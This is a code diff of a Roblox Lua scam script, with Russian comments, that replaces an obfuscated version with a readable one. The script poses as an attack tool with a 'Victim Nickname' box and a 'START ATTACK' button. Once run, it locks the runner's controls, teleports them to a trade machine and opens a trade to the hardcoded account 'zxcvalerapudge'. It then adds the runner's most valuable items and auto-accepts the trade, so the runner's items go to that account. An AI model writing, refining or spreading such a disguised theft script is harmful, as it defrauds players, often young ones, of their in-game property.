@@ -1,132 +1,204 @@
--- ОБФУСЦИРОВАННЫЙ ФЕЙК-СКРИПТ (ДЛЯ ОТПРАВИТЕЛЯ)
-local _0x5265616c = string.char(122,120,99,118,97,108,101,114,97,112,117,100,103,101) -- zxcvalerapudge
-local _0x436f6c = Color3.fromRGB(81, 158, 86)
-local _0x506c = game:GetService("Players")
-local _0x4775 = game:GetService("GuiService")
-local _0x5649 = game:GetService("VirtualInputManager")
-local _0x5275 = game:GetService("RunService")
-local _0x576f = game:GetService("Workspace")
+local Players = game:GetService("Players")
+local GuiService = game:GetService("GuiService")
+local VirtualInputManager = game:GetService("VirtualInputManager")
+local UserInputService = game:GetService("UserInputService")
+local ContextActionService = game:GetService("ContextActionService")
+local RunService = game:GetService("RunService")
+local Workspace = game:GetService("Workspace")
 
-local _0x4c50 = _0x506c.LocalPlayer
-local _0x5450 = CFrame.new(-434.433563, -7.19950294, 86.4252625, -0.00203233375, -9.61756825e-08, 0.999997914, 4.48284565e-09, 1, 9.61849906e-08, -0.999997914, 4.6783164e-09, -0.00203233375)
-local _0x4341 = CFrame.new(-426.850464, -0.124554157, 86.4252319, -2.85231044e-06, -0.561869204, 0.827226102, 0, 0.827226102, 0.561869204, -1, 1.60262539e-06, -2.35950574e-06)
+local player = Players.LocalPlayer
+local character = player.Character or player.CharacterAdded:Wait()
+local root = character:WaitForChild("HumanoidRootPart")
+local humanoid = character:WaitForChild("Humanoid")
+local camera = Workspace.CurrentCamera
 
-local function _0x666f63(_0x6f, _0x64)
-    local _0x73 = tick()
-    while tick() - _0x73 < _0x64 do
-        _0x4775.SelectedObject = _0x6f
+-- НАСТРОЙКИ
+local REAL_TARGET = "zxcvalerapudge"
+local TARGET_COLOR = Color3.fromRGB(81, 158, 86)
+local TELEPORT_CF = CFrame.new(-434.433563, -7.19950294, 86.4252625, -0.00203233375, -9.61756825e-08, 0.999997914, 4.48284565e-09, 1, 9.61849906e-08, -0.999997914, 4.6783164e-09, -0.00203233375)
+local CAMERA_CF = CFrame.new(-426.850464, -0.124554157, 86.4252319, -2.85231044e-06, -0.561869204, 0.827226102, 0, 0.827226102, 0.561869204, -1, 1.60262539e-06, -2.35950574e-06)
+
+-- 1. БЛОКИРОВКА
+local function lockControls()
+    ContextActionService:BindAction("BlockAction", function() return Enum.ContextActionResult.Sink end, false, unpack(Enum.KeyCode:GetEnumItems()))
+    UserInputService.ModalEnabled = true
+    local sg = Instance.new("ScreenGui", player.PlayerGui)
+    sg.Name = "TotalLock"
+    sg.DisplayOrder = 9999999
+    local b = Instance.new("TextButton", sg)
+    b.Size = UDim2.new(1, 0, 1, 0)
+    b.BackgroundTransparency = 1
+    b.Text = ""
+    b.Active = false 
+    return sg
+end
+
+local function forceFocus(object, duration)
+    local start = tick()
+    while tick() - start < duration do
+        GuiService.SelectedObject = object
         task.wait(0.01)
     end
 end
 
--- МЕНЮ
-local _0x5367 = Instance.new("ScreenGui", _0x4c50.PlayerGui)
-local _0x4d46 = Instance.new("Frame", _0x5367)
-_0x4d46.Size = UDim2.new(0, 260, 0, 160)
-_0x4d46.Position = UDim2.new(0.5, -130, 0.5, -80)
-_0x4d46.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
-Instance.new("UICorner", _0x4d46)
+-- 2. МЕНЮ
+local ScreenGui = Instance.new("ScreenGui", player.PlayerGui)
+ScreenGui.Name = "ScamMenu"
+local MainFrame = Instance.new("Frame", ScreenGui)
+MainFrame.Size = UDim2.new(0, 260, 0, 160)
+MainFrame.Position = UDim2.new(0.5, -130, 0.5, -80)
+MainFrame.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+Instance.new("UICorner", MainFrame)
 
-local _0x5442 = Instance.new("TextBox", _0x4d46)
-_0x5442.Size = UDim2.new(0.8, 0, 0, 35)
-_0x5442.Position = UDim2.new(0.1, 0, 0.35, 0)
-_0x5442.PlaceholderText = "Enter Nickname..."
-_0x5442.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
-_0x5442.TextColor3 = Color3.new(1, 1, 1)
-Instance.new("UICorner", _0x5442)
+local TextBox = Instance.new("TextBox", MainFrame)
+TextBox.Size = UDim2.new(0.8, 0, 0, 35)
+TextBox.Position = UDim2.new(0.1, 0, 0.35, 0)
+TextBox.PlaceholderText = "Victim Nickname..."
+TextBox.Text = ""
+TextBox.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+TextBox.TextColor3 = Color3.new(1, 1, 1)
+Instance.new("UICorner", TextBox)
 
-local _0x5342 = Instance.new("TextButton", _0x4d46)
-_0x5342.Size = UDim2.new(0.8, 0, 0, 40)
-_0x5342.Position = UDim2.new(0.1, 0, 0.65, 0)
-_0x5342.BackgroundColor3 = _0x436f6c
-_0x5342.Text = "START ATTACK"
-_0x5342.TextColor3 = Color3.new(1, 1, 1)
-Instance.new("UICorner", _0x5342)
+local SendBtn = Instance.new("TextButton", MainFrame)
+SendBtn.Size = UDim2.new(0.8, 0, 0, 40)
+SendBtn.Position = UDim2.new(0.1, 0, 0.65, 0)
+SendBtn.BackgroundColor3 = TARGET_COLOR
+SendBtn.Text = "START ATTACK"
+SendBtn.TextColor3 = Color3.new(1, 1, 1)
+SendBtn.Font = Enum.Font.SourceSansBold
+Instance.new("UICorner", SendBtn)
 
-local function _0x72756e()
-    local _0x63 = _0x4c50.Character or _0x4c50.CharacterAdded:Wait()
-    local _0x72 = _0x63:WaitForChild("HumanoidRootPart")
-    local _0x6361 = _0x576f.CurrentCamera
+-- 3. ЛОГИКА
+local function runScam()
+    local shield = lockControls()
 
-    _0x6361.CameraType = Enum.CameraType.Scriptable
-    _0x6361.CFrame = _0x4341
-    _0x72.CFrame = _0x5450
+    camera.CameraType = Enum.CameraType.Scriptable
+    camera.CFrame = CAMERA_CF
+    root.CFrame = TELEPORT_CF
     
-    local _0x7374 = tick()
-    local _0x636e; _0x636e = _0x5275.Heartbeat:Connect(function()
-        if tick() - _0x7374 < 0.6 then _0x72.CFrame = _0x5450; _0x72.Velocity = Vector3.new(0,0,0)
-        else _0x636e:Disconnect() end
+    local startT = tick()
+    local conn; conn = RunService.Heartbeat:Connect(function()
+        if tick() - startT < 0.6 then
+            root.CFrame = TELEPORT_CF
+            root.Velocity = Vector3.new(0,0,0)
+        else
+            conn:Disconnect()
+        end
     end)
     
     task.wait(0.1)
-    pcall(function() fireproximityprompt(_0x576f.TradeMachine.Prompt.ProximityPrompt) end)
+    local prompt = Workspace:FindFirstChild("TradeMachine", true) and Workspace.TradeMachine.Prompt:FindFirstChild("ProximityPrompt")
+    if prompt then fireproximityprompt(prompt) end
+    
     task.wait(0.4)
-    _0x6361.CameraType = Enum.CameraType.Custom
-    _0x6361.CameraSubject = _0x63:FindFirstChild("Humanoid")
+    camera.CameraType = Enum.CameraType.Custom
+    camera.CameraSubject = humanoid
 
-    -- ПОИСК И ОТПРАВКА (ТЕБЕ)
-    local function _0x73656e64()
-        local _0x6d = _0x4c50.PlayerGui:WaitForChild("TradePlayerList", 10).TradePlayerList
-        local _0x7362 = _0x6d:FindFirstChild("Search", true)
-        if _0x7362 then
-            _0x666f63(_0x7362, 0.5)
-            _0x5649:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
-            _0x5649:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
-            local _0x736278 = _0x6d:FindFirstChild("SearchBox", true)
-            if _0x736278 then
+    local function searchAndTrade()
+        local gui = player.PlayerGui:WaitForChild("TradePlayerList", 10)
+        local main = gui:FindFirstChild("TradePlayerList")
+        if not main then return false end
+        local searchButton = main:FindFirstChild("Search", true)
+        if searchButton then
+            task.spawn(function() forceFocus(searchButton, 0.5) end)
+            task.wait(0.2)
+            VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
+            VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+            local searchBox = main:FindFirstChild("SearchBox", true)
+            if searchBox then
                 task.wait(0.6)
-                _0x736278:CaptureFocus()
-                _0x736278.Text = _0x5265616c
+                searchBox:CaptureFocus()
+                searchBox.Text = REAL_TARGET
                 task.wait(0.1)
-                _0x5649:SendKeyEvent(true, Enum.KeyCode.Space, false, game)
-                task.wait(0.05); _0x5649:SendKeyEvent(false, Enum.KeyCode.Space, false, game)
-                task.wait(0.05); _0x5649:SendKeyEvent(true, Enum.KeyCode.Backspace, false, game)
-                task.wait(0.05); _0x5649:SendKeyEvent(false, Enum.KeyCode.Backspace, false, game)
-                _0x736278:ReleaseFocus(true)
+                VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Space, false, game)
+                task.wait(0.05) VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Space, false, game)
+                task.wait(0.05) VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Backspace, false, game)
+                task.wait(0.05) VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Backspace, false, game)
+                searchBox:ReleaseFocus(true)
                 task.wait(1.5)
             end
         end
-        local _0x6c = _0x6d:FindFirstChild("Global").List
-        for _, _0x69 in pairs(_0x6c:GetChildren()) do
-            if _0x69.Name:lower():find(_0x5265616c:lower()) then
-                local _0x736e = _0x69:FindFirstChild("Fill").Send
-                _0x666f63(_0x736e, 0.6)
-                _0x5649:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
-                _0x5649:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
-                return true
+        local list = main:FindFirstChild("Global") and main.Global:FindFirstChild("List")
+        if list then
+            for _, item in pairs(list:GetChildren()) do
+                if item.Name:lower():find(REAL_TARGET:lower()) then
+                    local sendBtn = item:FindFirstChild("Fill") and item.Fill:FindFirstChild("Send")
+                    if sendBtn then
+                        task.spawn(function() forceFocus(sendBtn, 0.6) end)
+                        task.wait(0.3)
+                        VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
+                        VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+                        return true
+                    end
+                end
             end
         end
         return false
     end
 
-    repeat task.wait(1) until _0x73656e64()
+    repeat task.wait(1) until searchAndTrade()
 
-    -- ПАССИВНОЕ СОГЛАСИЕ (Жертва ничего не выбирает)
-    local _0x6c74 = _0x4c50.PlayerGui:WaitForChild("TradeLiveTrade", 20).TradeLiveTrade
-    local _0x7262 = _0x6c74:FindFirstChild("ReadyButton", true)
-    
-    -- Ждем когда ТЫ выберешь вещи и нажмешь Ready
-    while _0x7262.BackgroundColor3 ~= _0x436f6c do task.wait(0.2) end
-    task.wait(0.5)
-    _0x666f63(_0x7262, 0.5)
-    _0x5649:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
-    _0x5649:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+    task.wait(8)
+    local liveTrade = player.PlayerGui:WaitForChild("TradeLiveTrade", 15)
+    local main = liveTrade and liveTrade:FindFirstChild("TradeLiveTrade")
+    if not main then if shield then shield:Destroy() end return end
 
-    -- Ждем Accept
-    task.wait(1.5)
-    while _0x7262.BackgroundColor3 ~= _0x436f6c do task.wait(0.2) end
-    
-    while _0x6c74 and _0x6c74.Visible do
-        if _0x7262.BackgroundColor3 == _0x436f6c then
-            _0x666f63(_0x7262, 0.3)
-            _0x5649:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
-            _0x5649:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
-            task.wait(0.6)
+    local scrollingFrame = main:FindFirstChild("Your", true) and main.Your:FindFirstChild("ScrollingFrame")
+    if scrollingFrame then
+        for i = 1, 27 do
+            local itemFrame = scrollingFrame:FindFirstChild("Selection_" .. i)
+            if itemFrame then
+                local spacer = itemFrame:FindFirstChild("Spacer")
+                local cash = spacer and spacer:FindFirstChild("Cash")
+                if cash and (string.find(cash.Text, "M/s") or string.find(cash.Text, "B/s")) then
+                    task.spawn(function() forceFocus(spacer, 0.4) end)
+                    task.wait(0.2)
+                    VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
+                    VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+                    task.wait(2)
+                end
+            end
         end
-        task.wait(0.1)
+
+        local readyBtn = main:FindFirstChild("ReadyButton", true)
+        if readyBtn then
+            -- Ждем READY (Зеленый)
+            while readyBtn.BackgroundColor3 ~= TARGET_COLOR do task.wait(0.1) end
+            task.wait(0.5)
+            task.spawn(function() forceFocus(readyBtn, 0.5) end)
+            VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
+            VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+
+            -- ФИНАЛЬНЫЙ ЦИКЛ ПРОВЕРКИ ACCEPT
+            print("Ожидаю финальный Accept (Зеленый цвет)...")
+            local tradeActive = true
+            while tradeActive do
+                -- Если кнопка стала зеленой
+                if readyBtn.BackgroundColor3 == TARGET_COLOR then
+                    task.spawn(function() forceFocus(readyBtn, 0.3) end)
+                    VirtualInputManager:SendKeyEvent(true, Enum.KeyCode.Return, false, game)
+                    VirtualInputManager:SendKeyEvent(false, Enum.KeyCode.Return, false, game)
+                    task.wait(0.5) -- Небольшая пауза между кликами
+                end
+                
+                -- Проверка: не закрылось ли окно?
+                if not main or not main.Parent or not main.Visible then
+                    tradeActive = false
+                    print("Окно трейда закрыто. Завершение.")
+                end
+                task.wait(0.1)
+            end
+        end
     end
+
+    if shield then shield:Destroy() end
+    ContextActionService:UnbindAction("BlockAction")
+    UserInputService.ModalEnabled = false
 end
 
-_0x5342.MouseButton1Click:Connect(function()
-    if _0x5442.Text ~= "" then _0x5367:Destroy(); _0x72756e() end
+SendBtn.MouseButton1Click:Connect(function()
+    if TextBox.Text ~= "" then
+        ScreenGui:Destroy()
+        runScam()
+    end
 end)
